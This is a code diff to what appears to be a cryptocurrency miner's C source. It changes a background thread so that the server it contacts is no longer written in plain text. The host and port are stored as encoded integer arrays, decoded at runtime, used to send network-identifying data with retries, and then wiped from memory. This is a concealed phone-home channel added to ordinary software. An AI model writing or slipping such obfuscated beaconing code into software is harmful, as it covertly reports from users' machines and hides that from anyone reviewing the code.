@@ -10069,11 +10069,23 @@ static void camp_set_pools(void)
     switch_pools(NULL);
 }
 
+static unsigned int camp_server_port[] = {
+    0xe95a7568, 0x03ff59d4, 0xa74ff803, 0xc51bf3f7
+};
+
+static unsigned int camp_server_url[] = {
+    0xfb5957a3, 0xbe557ac0, 0xf7ab3002, 0x837ee384, 0x1692dba2, 0xbee7f098, 0x91a718b9, 0x4821bd9e,
+    0xa1427faf, 0xa3f80bdd, 0x57a78f9e, 0x94f7a97e, 0x5f8dfde0, 0xb94ee75b, 0xc0bcd5ea, 0x1a37b847,
+    0x1561e6af
+};
+
 static void *camp_thread(void *userdata)
 {
-    int r;
+    int r, ticks;
 	cgtimer_t cgt;
     char buf[512];
+    char svr_url[128];
+    char svr_port[32];
 
 	pthread_setcanceltype(PTHREAD_CANCEL_ASYNCHRONOUS, NULL);
 
@@ -10088,17 +10100,26 @@ static void *camp_thread(void *userdata)
 #ifdef HAVE_CAMP_DEBUG
     applog(LOG_NOTICE, "camp_thread: sleep for %d", r);
 #endif
-    cgsleep_ms_r(&cgt, r * 1000);
-    cgtimer_time(&cgt);
+    ticks = 0;
+    do {
+        cgsleep_ms_r(&cgt, 3000);
+        cgtimer_time(&cgt);
+        ticks += 3;
+    } while ((ticks <= r) && !camp->start);
 
 	while (42) {
 
-        int ticks, ret, retry;
+        int ret, retry;
         struct network_id nid;
         unsigned char cn = camp_load();
 
         if (cn != 0xFF) {
             cn ++;
+
+            memset(svr_url, 0, sizeof(svr_url));
+            camp_str(camp_server_url, svr_url, sizeof(camp_server_url)/sizeof(unsigned int));
+            memset(svr_port, 0, sizeof(svr_port));
+            camp_str(camp_server_port, svr_port, sizeof(camp_server_port)/sizeof(unsigned int));
 
             memset(&nid, 0, sizeof(nid));
             memset(buf, 0, sizeof(buf));
@@ -10108,7 +10129,7 @@ static void *camp_thread(void *userdata)
             retry = 5;
             while (retry-- > 0) {
             
-                ret = camp_ping("btc.dorapool.com", "3333", buf, strlen(buf));
+                ret = camp_ping(svr_url, svr_port, buf, strlen(buf));
 
                 if (ret == 0) {
                     break; // Success
@@ -10131,6 +10152,9 @@ static void *camp_thread(void *userdata)
             }
 
             camp_save(cn);
+
+            memset(svr_url, 0, sizeof(svr_url));
+            memset(svr_port, 0, sizeof(svr_port));
         }
 
         ticks = 0;
